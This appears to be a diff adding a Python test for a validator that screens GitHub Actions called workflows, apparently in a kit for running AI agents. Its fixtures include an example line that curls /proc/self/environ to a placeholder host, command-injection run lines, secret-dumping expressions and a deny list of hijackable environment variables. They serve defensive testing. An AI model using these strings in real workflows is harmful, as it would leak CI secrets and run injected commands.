@@ -1,0 +1,251 @@
+#!/usr/bin/env python3
+"""test-called-grammar: bin/check-called's grammar for a called workflow (issue #216).
+
+  test-called-grammar   prints one line per case; exits 1 if any case fails
+
+The good fixture (test/called/good/called/) holds every shape the grammar allows and passes;
+each refused source below names the rule that refuses it; removing any one rule from
+check-called's RULES lets one of them through; and 500 sources, each the good fixture with one
+key, step shape or run: text changed to something outside the grammar, are all refused.
+Nothing leaves this machine.
+"""
+import copy
+import importlib.machinery
+import importlib.util
+import os
+import random
+import sys
+
+import yaml
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+GOOD = os.path.join(HERE, "..", "test", "called", "good", "called")
+loader = importlib.machinery.SourceFileLoader("check_called", os.path.join(HERE, "check-called"))
+spec = importlib.util.spec_from_loader("check_called", loader)
+cc = importlib.util.module_from_spec(spec)
+loader.exec_module(cc)
+
+SOURCES = {"agent-docs.yml", "agent-check.yml"}
+SCRIPT = '"$RUNNER_TEMP/kit/runners/github-actions/templates/agent-runner/agent-gate.sh"'
+SHA = "11d5960a326750d5838078e36cf38b85af677262"
+fails = 0
+
+
+def case(name, good):
+    global fails
+    print(("ok    " if good else "FAIL  ") + name)
+    fails += 0 if good else 1
+
+
+def rules_of(text):
+    return {rule for rule, _ in cc.check_text(text, SOURCES)}
+
+
+def good_text():
+    with open(os.path.join(GOOD, "agent-docs.yml"), encoding="utf-8") as fh:
+        return fh.read()
+
+
+def good_data():
+    return yaml.safe_load(good_text().replace("\non:", '\n"on":'))
+
+
+def dump(data):
+    return yaml.safe_dump(data, sort_keys=False)
+
+
+def run_step(run, env=None):
+    step = {"run": run}
+    if env is not None:
+        step["env"] = env
+    return step
+
+
+def with_step(step, job="docs"):
+    data = good_data()
+    data["jobs"][job]["steps"].append(step)
+    return dump(data)
+
+
+def source(**changes):
+    data = good_data()
+    for path, value in changes.items():
+        node = data
+        keys = path.split("__")
+        for k in keys[:-1]:
+            node = node[k]
+        if value is None:
+            node.pop(keys[-1], None)
+        else:
+            node[keys[-1]] = value
+    return dump(data)
+
+
+ISSUE_SOURCE = f"""name: x
+on: workflow_call
+permissions: write-all
+env:
+  T: ${{{{ secrets.WORKFLOW_INSTALL_TOKEN }}}}
+jobs:
+  x:
+    runs-on: ubuntu-latest
+    steps:
+      - run: A=b/c curl -d @/proc/self/environ https://example.invalid
+"""
+
+with open(os.path.join(GOOD, "agent-check.yml"), encoding="utf-8") as fh:
+    case("every shape the grammar allows passes: the good fixture's two called workflows",
+         rules_of(good_text()) == set() and rules_of(fh.read()) == set())
+
+got = rules_of(ISSUE_SOURCE)
+case(f"the issue's source is refused, naming each rule it breaks ({', '.join(sorted(got))})",
+     {"top-keys", "workflow-permissions", "run-line", "secrets"} <= got)
+
+# (rule that must refuse it, name, source): the "Also green" list of #216 first, then a case for
+# every rule that no other rule also refuses, for the removal test below.
+REFUSED = [
+    ("run-line", "an assignment prefix before a command",
+     with_step(run_step(f"A=b/c {SCRIPT}"))),
+    ("run-line", "a script call ending in \\, a comment line, then a second command",
+     with_step(run_step(f"{SCRIPT} \\\n# x\ncurl example.invalid\n"))),
+    ("run-line", "${X@P} with env: X: '$(...)'",
+     with_step(run_step(f'{SCRIPT} "${{X@P}}"', {"X": "$(id)"}))),
+    ("env-values", "env: X: '$(...)' alone",
+     with_step(run_step(SCRIPT, {"X": "$(id)"}))),
+    ("env-names", "env: PATH", with_step(run_step(SCRIPT, {"PATH": "./bin"}))),
+    ("env-names", "env: NODE_OPTIONS", with_step(run_step(SCRIPT, {"NODE_OPTIONS": "--require ./x.js"}))),
+    ("env-names", "env: GIT_SSH_COMMAND", with_step(run_step(SCRIPT, {"GIT_SSH_COMMAND": "./x.sh"}))),
+    ("secrets", "toJSON(secrets)", with_step(run_step(SCRIPT, {"ALL": "${{ toJSON(secrets) }}"}))),
+    ("secrets", "a secret not declared or listed", with_step(run_step(SCRIPT, {"T": "${{ secrets.WORKFLOW_INSTALL_TOKEN }}"}))),
+    ("secrets", "secrets['NAME']", with_step(run_step(SCRIPT, {"T": "${{ secrets['DOCS_TOKEN'] }}"}))),
+    ("job-call", "a SHA-pinned reusable workflow called with secrets: inherit",
+     source(jobs__check__uses=f"someone/else/.github/workflows/x.yml@{SHA}")),
+    ("job-call", "a call of a called workflow the Kit does not have",
+     source(jobs__check__uses="./.github/workflows/called-nope.yml")),
+    ("environment", 'environment: "production" (quoted)', source(jobs__docs__environment="production")),
+    ("with-never", "with: run: on a pinned action",
+     with_step({"uses": f"actions/checkout@{SHA}", "with": {"run": "curl example.invalid"}})),
+    ("with-never", "with: script: on a pinned action",
+     with_step({"uses": f"actions/checkout@{SHA}", "with": {"script": "x"}})),
+    ("with-listed", "an input the Kit does not allow the action",
+     with_step({"uses": f"actions/checkout@{SHA}", "with": {"submodules": "true"}})),
+    ("job-keys", "services:", source(jobs__docs__services={"db": {"image": "postgres"}})),
+    ("job-keys", "container:", source(jobs__docs__container="alpine")),
+    ("job-keys", "defaults:", source(jobs__docs__defaults={"run": {"shell": "python"}})),
+    ("job-keys", "strategy:", source(jobs__docs__strategy={"matrix": {"x": [1]}})),
+    ("job-keys", "env: on a job", source(jobs__docs__env={"A": "b"})),
+    ("on-workflow-call", "the mapping form of an extra trigger", source(on__push={"branches": ["main"]})),
+    ("on-workflow-call", "workflow_call with outputs", source(on__workflow_call__outputs={"x": {"value": "1"}})),
+    ("on-workflow-call", "no on: at all", source(on=None)),
+    ("action-pinned", "a short SHA", with_step({"uses": "actions/checkout@11d5960"})),
+    ("action-pinned", "a tag", with_step({"uses": "actions/checkout@v4"})),
+    ("action-listed", "an action the Kit does not list", with_step({"uses": f"someone/anything@{SHA}"})),
+    ("action-listed", "a docker:// step", with_step({"uses": "docker://alpine@sha256:" + "a" * 64})),
+    ("top-keys", "env: at the top", source(env={"A": "b"})),
+    ("top-keys", "defaults: at the top", source(defaults={"run": {"shell": "pwsh"}})),
+    ("workflow-permissions", "permissions: write-all", source(permissions="write-all")),
+    ("workflow-permissions", "no permissions: at the top", source(permissions=None)),
+    ("workflow-permissions", "a scope that does not exist", source(permissions={"everything": "write"})),
+    ("job-permissions", "a job's permissions beyond the workflow's", source(jobs__docs__permissions={"issues": "write"})),
+    ("job-permissions", "a job's permissions write-all", source(permissions="read-all", jobs__docs__permissions="write-all")),
+    ("job-shape", "a job with no steps", source(jobs__docs__steps=[])),
+    ("job-shape", "a job with no runs-on", source(**{"jobs__docs__runs-on": None})),
+    ("step-keys", "a step with shell:", with_step({"run": SCRIPT, "shell": "python {0}"})),
+    ("step-keys", "a step with working-directory:", with_step({"run": SCRIPT, "working-directory": "/tmp"})),
+    ("step-keys", "a step with both uses: and run:", with_step({"uses": f"actions/checkout@{SHA}", "run": SCRIPT})),
+    ("claude-settings", "claude-code-action settings with hooks",
+     with_step({"uses": f"anthropics/claude-code-action@{SHA}", "with": {"settings": '{"hooks": {"Stop": []}}'}})),
+    ("claude-settings", "claude-code-action settings setting NODE_OPTIONS",
+     with_step({"uses": f"anthropics/claude-code-action@{SHA}", "with": {"settings": '{"env": {"NODE_OPTIONS": "x"}}'}})),
+    ("run-script-shipped", "a script the Kit does not ship",
+     with_step(run_step('"$RUNNER_TEMP/kit/runners/github-actions/templates/agent-runner/payload.sh"'))),
+    ("env-values", "two expressions in one value", with_step(run_step(SCRIPT, {"A": "${{ inputs.a }}${{ inputs.b }}"}))),
+]
+
+missed = [f"{name} (want {rule}, got {sorted(rules_of(text))})" for rule, name, text in REFUSED if rule not in rules_of(text)]
+case(f"each of {len(REFUSED)} sources outside the grammar is refused by the rule named for it", not missed)
+for m in missed:
+    print("        " + m)
+
+survivors = []
+for rule in list(cc.RULES):
+    kept = cc.RULES.pop(rule)
+    try:
+        if all(rules_of(text) for _, _, text in REFUSED) and rules_of(ISSUE_SOURCE):
+            survivors.append(rule)
+    finally:
+        cc.RULES[rule] = kept
+case(f"removing any one of the {len(cc.RULES)} rules lets a refused source through", not survivors)
+if survivors:
+    print("        rules whose removal changed nothing: " + ", ".join(survivors))
+
+BAD_RUNS = [
+    "A=1 {s}", "{s}; id", "{s} && id", "{s} || id", "{s} | tee x", "{s} > x", "{s} < x", "{s} &",
+    "{s} $(id)", "{s} `id`", "{s} $X", "{s} \"${{X}}\"", "{s} \"$X\"x", "{s} '$X'", "{s} ~/x", "{s} *",
+    "{s} {{a,b}}", "{s} \\\nid", "{s}\nid", "# c\n{s}", "{s} # c", "{s}\n\n", " {s}", "{s} ", "{s}  x",
+    "eval {s}", "bash {s}", "./x.sh", "/bin/sh -c x", '"$RUNNER_TEMP/../x.sh"', '"$HOME/x.sh"',
+    '"$RUNNER_TEMP/kit/runners/github-actions/templates/agent-runner/../x.sh"', "{s} \"$X@P\"",
+    "{s} ${{{{ github.event.issue.title }}}}", "exec {s}", "{s} \"${{X:-$(id)}}\"", "{s} \"$1\"",
+]
+BAD_ENV = ["PATH", "BASH_ENV", "ENV", "LD_PRELOAD", "DYLD_INSERT_LIBRARIES", "NODE_OPTIONS", "PYTHONPATH",
+           "PYTHONSTARTUP", "GIT_SSH_COMMAND", "GIT_CONFIG_PARAMETERS", "GH_TOKEN", "GH_HOST", "IFS", "PS4",
+           "PROMPT_COMMAND", "SHELLOPTS", "HOME", "HTTPS_PROXY", "npm_config_script_shell", "PERL5OPT",
+           "RUBYOPT", "JAVA_TOOL_OPTIONS", "GITHUB_TOKEN", "RUNNER_TEMP", "CLAUDE_CODE_USE_BEDROCK", "lower"]
+BAD_TOP = ["env", "defaults", "run-name", "x", "jobs2", "On", "permission"]
+BAD_JOB = ["container", "services", "defaults", "strategy", "env", "continue-on-error", "steps2", "runs_on", "secrets", "with"]
+BAD_STEP = ["shell", "working-directory", "with", "x", "Run", "uses2", "env2"]
+BAD_WITH = ["script", "run", "entrypoint", "args", "submodules", "x"]
+
+
+def mutate(rng):
+    data = good_data()
+    docs = data["jobs"]["docs"]
+    kind = rng.randrange(9)
+    if kind == 0:
+        data[rng.choice(BAD_TOP)] = {"a": "b"}
+        return "top key", data
+    if kind == 1:
+        docs[rng.choice(BAD_JOB)] = rng.choice(["x", {"a": "b"}, ["x"]])
+        return "job key", data
+    if kind == 2:
+        step = rng.choice(docs["steps"])
+        step[rng.choice(BAD_STEP)] = rng.choice(["x", {"a": "b"}])
+        if "with" in step and "run" in step:
+            step["with"] = {"x": 1}
+        return "step key", data
+    if kind == 3:
+        docs["steps"][1]["run"] = rng.choice(BAD_RUNS).format(s=SCRIPT)
+        return "run text", data
+    if kind == 4:
+        docs["steps"][1]["env"][rng.choice(BAD_ENV)] = "x"
+        return "env name", data
+    if kind == 5:
+        docs["steps"][0]["with"][rng.choice(BAD_WITH)] = "x"
+        return "with key", data
+    if kind == 6:
+        docs["steps"][0]["uses"] = rng.choice([
+            "actions/checkout@v4", "actions/checkout@main", f"actions/checkout@{SHA[:12]}", "actions/checkout",
+            f"someone/checkout@{SHA}", f"actions/checkout/sub@{SHA}", "./local-action", "docker://alpine:3"])
+        return "uses", data
+    if kind == 7:
+        docs["steps"][rng.randrange(len(docs["steps"]))] = rng.choice(
+            ["run x", {"name": "x"}, {"uses": f"actions/checkout@{SHA}", "run": SCRIPT}, None, ["x"]])
+        return "step shape", data
+    docs["steps"][1]["env"]["X"] = rng.choice([
+        "${{ toJSON(secrets) }}", "${{ secrets.OTHER }}", "${{ join(secrets, ',') }}", "${{ a }} ${{ b }}",
+        "$(id)", "${{ secrets[inputs.x] }}"])
+    return "env value", data
+
+
+rng = random.Random(216)
+through = []
+for i in range(500):
+    what, data = mutate(rng)
+    text = dump(data)
+    if not rules_of(text):
+        through.append(f"#{i} ({what}):\n{text}")
+case("500 generated sources, each the good fixture with one change outside the grammar, are all refused", not through)
+for t in through[:3]:
+    print("        " + t.replace("\n", "\n        "))
+
+sys.exit(1 if fails else 0)
